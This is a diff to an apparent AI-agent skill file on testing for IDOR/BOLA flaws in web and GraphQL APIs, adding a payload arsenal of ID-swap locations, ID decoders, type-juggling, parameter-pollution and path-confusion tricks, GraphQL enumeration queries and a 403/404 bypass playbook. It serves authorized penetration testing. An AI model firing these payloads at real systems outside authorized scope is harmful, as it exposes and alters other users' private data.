@@ -1,7 +1,7 @@
 ---
 name: godmode-idor
-description: "IDOR / Broken Object Level Authorization (BOLA) for authorized web and API testing: finding and exploiting object references that the server fails to authorize. Covers object-reference discovery (path, query, body, header, GraphQL, nested IDs), enumeration of sequential IDs, UUID/hashid/base64 pitfalls, horizontal vs vertical escalation, blind/write/delete IDOR, HTTP method and parameter-pollution bypasses, mass-assignment overlap, and BOLA across REST/GraphQL APIs. Automation with Burp Autorize, AuthMatrix, Auth Analyzer, and InQL. Load when testing any endpoint that takes an object identifier, when checking multi-tenant isolation, or triaging suspected IDOR/BOLA (OWASP API1:2023, A01)."
-version: "1.0.0"
+description: "IDOR / Broken Object Level Authorization (BOLA) for authorized web and API testing: finding and exploiting object references that the server fails to authorize. Covers object-reference discovery (path, query, body, header, GraphQL, nested IDs), enumeration of sequential IDs, UUID/hashid/base64 pitfalls, horizontal vs vertical escalation, blind/write/delete IDOR, HTTP method and parameter-pollution bypasses, mass-assignment overlap, and BOLA across REST/GraphQL APIs. Automation with Burp Autorize, AuthMatrix, Auth Analyzer, and InQL. Companion arsenal.md (enumeration + ID-format + bypass payloads) and bypasses.md. Load when testing any endpoint that takes an object identifier, when checking multi-tenant isolation, or triaging suspected IDOR/BOLA (OWASP API1:2023, A01)."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API"
@@ -74,6 +74,16 @@ sources:
     kind: tool
   - title: "HackTricks — IDOR"
     url: "https://book.hacktricks.xyz/pentesting-web/idor"
+    kind: research
+  - title: "A Systematic Taxonomy of BOLA from Public Bug-Bounty Disclosures (arXiv)"
+    url: "https://arxiv.org/abs/2605.25865"
+    date: "2026"
+    kind: research
+  - title: "Escape — IDOR in GraphQL (node IDs, global object identification)"
+    url: "https://escape.tech/blog/idor-in-graphql"
+    kind: blog
+  - title: "PayloadsAllTheThings — Insecure Direct Object References"
+    url: "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Direct%20Object%20References"
     kind: research
 ---
 
@@ -214,6 +224,70 @@ An IDOR on *which* object plus mass assignment on *which fields* is a common com
 
 ---
 
+## Payload Arsenal
+
+Curated high-signal set below; the **exhaustive** enumeration patterns, ID-format decoders, method/param/shape bypasses, and GraphQL BOLA payloads are in [`arsenal.md`](arsenal.md). Each is annotated with when/why it works. Authorized scope and provisioned accounts only.
+
+### Reference locations to swap (fire the same swap at every one)
+
+```text
+Path segment:   /api/users/{ID}/...        /orders/{ID}        /files/{KEY}/download
+Query:          ?user_id={ID}  ?account={ID}  ?doc={KEY}  ?tenant={SLUG}
+Body (JSON):    {"userId":{ID}}   {"orderId":{ID}}   nested {"owner":{"id":{ID}}}
+Headers:        X-User-Id / X-Account-Id / X-Tenant / X-Customer-Id: {ID}
+Cookie:         uid={ID}; tenant={SLUG}   (sometimes trusted for scoping)
+GraphQL:        node(id:"{B64}")   user(id:{ID})   relByIdConnection(id:"{ID}")
+Filenames/keys: export job IDs, S3 keys, invite/reset tokens, WS message ids
+```
+
+### ID-format decoders (an "unguessable" ID is usually reversible)
+
+```bash
+echo 'MTAwMg==' | base64 -d                 # base64 -> 1002
+echo 'T3JkZXI6MTAwMg==' | base64 -d          # GraphQL global id -> "Order:1002"
+python3 -c "import hashids;print(hashids.Hashids().decode('gY'))"   # hashids -> int
+# hex id 0x3ea = 1002 ; mongo ObjectId: first 8 hex = unix ts (predictable window)
+# UUIDv1 = timestamp+MAC (partially predictable) ; UUIDv4 random (leak it instead)
+```
+
+### Shape / type / wrapping tricks (confuse the authz check, not the lookup)
+
+```text
+?id=1002         {"id":1002}         (baseline)
+?id[]=1002       {"id":[1002]}        array-wrap: check keyed on scalar, lookup takes first
+{"id":"1002"}    {"id":1002.0}        type juggle (string vs int vs float)
+{"id":{"$ne":1001}}  {"id":{"id":1002}}  object-wrap -> NoSQL / nested bind (see godmode-sqli)
+?id=1001&id=1002   id=1001%26id=1002   HPP: authz reads one copy, data layer the other
+/orders/1001/../1002   /orders/1002%2f   /orders/1002.json   path-confusion variants
+```
+
+### GraphQL BOLA (object checks skip nested resolvers & aliases)
+
+```graphql
+query { node(id:"T3JkZXI6MTAwMg==") { ... on Order { total shippingAddress } } }  # global id, no per-field authz
+query { a:order(id:1001){total} b:order(id:1002){total} c:order(id:1003){total} }  # aliased enumeration (cap it)
+query { me { organization { members { id email } } } }                             # over-fetch via relation
+```
+
+---
+
+## Bypass Playbook
+
+When an object endpoint answers `403`/`404`/empty, do **not** conclude "secure" — run the tree below; the full set lives in [`bypasses.md`](bypasses.md). 404 is frequently the *authorized-denied* response in disguise.
+
+```text
+Guarded? vary ONE dimension at a time and watch for a 200 / different body:
+  method    GET<->POST<->PUT<->PATCH<->DELETE<->HEAD ; + X-HTTP-Method-Override: GET
+  location  move the id: path -> query -> body -> header -> cookie (authz keys off one)
+  shape     id as array / object / string / float ; duplicate (HPP)
+  version   /v1/ vs /v2/ vs /internal/ vs mobile host (old route lacks the check)
+  content   Content-Type flip form<->json<->xml ; authz sometimes parses only one
+  path      trailing / ; .json ; %2f ; /./ ; case ; ..;/ (proxy vs app normalization)
+  leak-first  pull the valid target id from a list/export/search/GraphQL before brute force
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 IDOR/BOLA is overwhelmingly a per-app logic flaw (few library CVEs); the "current" column is methodology and recurring patterns. Verify any CVE before citing.
@@ -221,8 +295,10 @@ IDOR/BOLA is overwhelmingly a per-app logic flaw (few library CVEs); the "curren
 | Date | Technique / pattern | Applies to | Notes / Source |
 |---|---|---|---|
 | 2023 | **BOLA = #1 API risk** (API1:2023) — object-level checks missing on REST/GraphQL endpoints | APIs (REST/GraphQL) | OWASP API Security Top 10 2023 |
+| 2026 | **BOLA taxonomy from 100+ HackerOne disclosures** — ~78% of triaged reports confirmed BOLA; *action-level* BOLA (mutate/trigger another user's object) ≈ 42% — reinforces testing write/transfer verbs, not just read | REST + GraphQL APIs | arXiv systematic taxonomy (2026) |
+| 2025 | **GraphQL global-ID (`node(id:)`) enumeration** — base64 `Type:int` IDs enumerated unauthenticated; per-field authz missing on `node`/relation resolvers | Relay-style GraphQL | Escape — IDOR in GraphQL; public $25k disclosure |
 | 2024 | **Advanced IDOR bypasses** — method swap, param pollution, ID wrapping/encoding, blind IDOR via side effects | modern APIs behind gateways | Intigriti IDOR guide |
-| ongoing | **UUID/hashid false confidence** — "unguessable" IDs leaked by list/export/GraphQL endpoints, or reversible encodings | apps relying on ID obscurity | PortSwigger / HackTricks |
+| ongoing | **UUID/hashid false confidence** — "unguessable" IDs leaked by list/export/GraphQL/webhook endpoints, or reversible encodings; UUIDv1 time+MAC partly predictable | apps relying on ID obscurity | PortSwigger / HackTricks / Escape |
 | ongoing | **GraphQL node() + batched aliases** — enumerate objects bypassing per-field authz | GraphQL APIs | InQL methodology |
 | ongoing | **Blind/write IDOR** — no data returned, but the mutation succeeds (email change, address, funds) | mutation endpoints | test PUT/DELETE/transfer, not just GET |
 
@@ -240,7 +316,7 @@ IDOR/BOLA is overwhelmingly a per-app logic flaw (few library CVEs); the "curren
 - supply the id as array/object to confuse type-based checks
 ```
 
-404 can mean "not authorized" (deliberate) *or* "wrong shape" — vary the request before writing it off.
+404 can mean "not authorized" (deliberate) *or* "wrong shape" — vary the request before writing it off. See the full matrix (verb, id-location, HPP, type-juggle, path-normalization, version downgrade, content-type flip, leak-first) in [`bypasses.md`](bypasses.md).
 
 ---
 
